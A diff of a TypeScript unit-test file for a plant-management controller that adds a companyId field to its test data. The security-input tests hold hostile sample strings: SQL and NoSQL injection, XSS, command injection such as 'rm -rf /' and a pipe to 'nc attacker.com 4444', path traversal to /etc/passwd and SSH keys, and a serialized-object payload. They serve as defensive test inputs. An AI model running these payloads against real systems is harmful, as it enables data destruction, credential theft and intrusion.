@@ -11,6 +11,7 @@ class PlantTestDataFactory {
   static createValidPlantRequestDto(): PlantRequestDto {
     return {
       plantId: 'PLANT001',
+      companyId: 'COMPANY001',
       plantNm: 'Test Plant Factory',
       createdBy: 'admin',
       createdDt: '2023-01-01T00:00:00.000Z',
@@ -22,6 +23,7 @@ class PlantTestDataFactory {
   static createMinimalPlantRequestDto(): PlantRequestDto {
     return {
       plantId: 'PLANT002',
+      companyId: 'COMPANY001',
       plantNm: 'Minimal Plant',
       createdBy: 'user',
       changedBy: 'user'
@@ -31,6 +33,7 @@ class PlantTestDataFactory {
   static createPlantEntity(dto: PlantRequestDto): PlantEntity {
     return new PlantEntity(
       dto.plantId,
+      dto.companyId,
       dto.plantNm,
       dto.createdBy,
       dto.createdDt ? new Date(dto.createdDt) : new Date(),
@@ -415,6 +418,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT003',
+          companyId: 'COMPANY001',
           plantNm: 'Same ChangedBy Plant',
           createdBy: 'admin',
           changedBy: 'admin' // changedBy sama dengan createdBy
@@ -438,6 +442,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: '',
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
           changedBy: 'admin'
@@ -452,6 +457,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: '',
           createdBy: 'admin',
           changedBy: 'admin'
@@ -466,6 +472,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: '',
           changedBy: 'admin'
@@ -480,6 +487,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
           changedBy: ''
@@ -508,6 +516,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: any = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: null,
           createdBy: 'admin',
           changedBy: 'admin'
@@ -535,6 +544,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: any = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
           changedBy: NaN
@@ -549,6 +559,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
           changedBy: 'admin',
@@ -574,6 +585,7 @@ describe('PlantController', () => {
         const longString = 'A'.repeat(10000);
         const dto: PlantRequestDto = {
           plantId: longString,
+          companyId: longString,
           plantNm: longString,
           createdBy: longString,
           changedBy: longString
@@ -595,6 +607,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: "'; DROP TABLE plants; --",
+          companyId: 'COMPANY001',
           plantNm: 'Test Plant',
           createdBy: 'admin',
           changedBy: 'admin'
@@ -614,6 +627,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: '<script>alert("XSS")</script>',
           createdBy: 'admin',
           changedBy: 'admin'
@@ -633,6 +647,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: 'Plant; rm -rf /',
           createdBy: 'admin && whoami',
           changedBy: 'admin'
@@ -652,6 +667,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: '../../../etc/passwd',
+          companyId: 'COMPANY001',
           plantNm: '..\\windows\\system32',
           createdBy: 'admin',
           changedBy: 'admin'
@@ -671,6 +687,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT\u0000\u001F',
+          companyId: 'COMPANY001',
           plantNm: '\u007F\uFEFF Plant',
           createdBy: 'admin\u200B',
           changedBy: 'admin'
@@ -690,6 +707,7 @@ describe('PlantController', () => {
         // Arrange
         const dto: PlantRequestDto = {
           plantId: 'PLANT001',
+          companyId: 'COMPANY001',
           plantNm: '{"$ne": null}',
           createdBy: '{\"$gt\": \"\"}',
           changedBy: 'admin'
@@ -715,6 +733,7 @@ describe('PlantController', () => {
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(),
@@ -741,12 +760,14 @@ describe('PlantController', () => {
         const id = 'PLANT002';
         const dto: PlantRequestDto = {
           plantId: 'WILL_BE_OVERRIDDEN', // This should be ignored
+          companyId: 'COMPANY002',
           plantNm: 'Updated Plant Name',
           createdBy: 'original_user',
           changedBy: 'updater'
         };
         const expectedEntity = new PlantEntity(
           id, // ID from path parameter
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -771,6 +792,7 @@ describe('PlantController', () => {
         const id = 'PLANT003';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: 'Custom Dates Plant',
           createdBy: 'admin',
           createdDt: '2022-01-01T00:00:00.000Z',
@@ -779,6 +801,7 @@ describe('PlantController', () => {
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(),
@@ -840,6 +863,7 @@ describe('PlantController', () => {
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const expectedEntity = new PlantEntity(
           id, // Empty ID
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -863,6 +887,7 @@ describe('PlantController', () => {
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -885,6 +910,7 @@ describe('PlantController', () => {
         const id = 'PLANT001';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: 'Invalid Date Plant',
           createdBy: 'admin',
           createdDt: 'not-a-date',
@@ -894,6 +920,7 @@ describe('PlantController', () => {
         
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date('not-a-date'), // Invalid Date object
@@ -918,6 +945,7 @@ describe('PlantController', () => {
         const dto = PlantTestDataFactory.createValidPlantRequestDto();
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -940,12 +968,14 @@ describe('PlantController', () => {
         const id = 'PLANT001';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: '<script>alert("Updated XSS")</script>',
           createdBy: '<img src=x onerror=alert("XSS")>',
           changedBy: '<svg onload=alert("XSS")>'
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -967,12 +997,14 @@ describe('PlantController', () => {
         const id = 'PLANT001; rm -rf /';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: 'Plant `whoami`',
           createdBy: 'admin && cat /etc/passwd',
           changedBy: 'user | nc attacker.com 4444'
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -994,12 +1026,14 @@ describe('PlantController', () => {
         const id = '../../../etc/passwd';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: '..\\windows\\system32\\config',
           createdBy: '../../../../root/.ssh/id_rsa',
           changedBy: 'admin'
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -1021,12 +1055,14 @@ describe('PlantController', () => {
         const id = '\u0000\u001F\u007F\uFEFF';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: 'Plant\u200B\u200C\u200D',
           createdBy: 'admin\u2028\u2029',
           changedBy: '\uFFFE\uFFFF'
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           new Date(),
@@ -1048,6 +1084,7 @@ describe('PlantController', () => {
         const id = 'PLANT001';
         const dto: PlantRequestDto = {
           plantId: 'IGNORED',
+          companyId: 'COMPANY001',
           plantNm: 'Serialization Plant',
           createdBy: 'admin',
           createdDt: 'O:8:"stdClass":1:{s:4:"exec";s:10:"rm -rf /";}',
@@ -1056,6 +1093,7 @@ describe('PlantController', () => {
         };
         const expectedEntity = new PlantEntity(
           id,
+          dto.companyId,
           dto.plantNm,
           dto.createdBy,
           dto.createdDt ? new Date(dto.createdDt) : new Date(), // Will be Invalid Date
@@ -1363,6 +1401,7 @@ describe('PlantController', () => {
         // Arrange
         const requests = Array.from({ length: 5 }, (_, i) => ({
           plantId: `PLANT${String(i + 1).padStart(3, '0')}`,
+          companyId: `COMPANY${String(i + 1).padStart(3, '0')}`,
           plantNm: `Plant ${i + 1}`,
           createdBy: 'admin',
           changedBy: 'admin'
@@ -1403,9 +1442,9 @@ describe('PlantController', () => {
       it('harus menangani partial failure dalam batch operations', async () => {
         // Arrange
         const requests = [
-          { plantId: 'PLANT1', plantNm: 'Plant 1', createdBy: 'admin', changedBy: 'admin' },
-          { plantId: 'PLANT2', plantNm: 'Plant 2', createdBy: 'admin', changedBy: 'admin' },
-          { plantId: 'PLANT3', plantNm: 'Plant 3', createdBy: 'admin', changedBy: 'admin' },
+          { plantId: 'PLANT1', companyId: 'COMPANY001', plantNm: 'Plant 1', createdBy: 'admin', changedBy: 'admin' },
+          { plantId: 'PLANT2', companyId: 'COMPANY002', plantNm: 'Plant 2', createdBy: 'admin', changedBy: 'admin' },
+          { plantId: 'PLANT3', companyId: 'COMPANY003', plantNm: 'Plant 3', createdBy: 'admin', changedBy: 'admin' },
         ];
         
         mockService.create
@@ -1452,6 +1491,7 @@ describe('PlantController', () => {
         const operations = Array.from({ length: operationCount }, (_, i) => {
           const dto = {
             plantId: `STRESS_PLANT${i}`,
+            companyId: `STRESS_COMPANY${i}`,
             plantNm: `Stress Plant ${i}`,
             createdBy: 'admin',
             changedBy: 'admin'
@@ -1488,6 +1528,7 @@ describe('PlantController', () => {
           attackPayloads.map((payload, i) => {
             const dto = {
               plantId: `ATTACK${i}`,
+              companyId: 'COMPANY001',
               plantNm: payload,
               createdBy: payload,
               changedBy: 'admin'
@@ -1506,6 +1547,7 @@ describe('PlantController', () => {
         const legitimateDto = PlantTestDataFactory.createValidPlantRequestDto();
         const maliciousDto = {
           plantId: 'HACK001',
+          companyId: 'COMPANY001',
           plantNm: '<script>alert("hack")</script>',
           createdBy: 'admin; rm -rf /',
           changedBy: 'admin'
@@ -1527,3 +1569,4 @@ describe('PlantController', () => {
     });
   });
 });
+
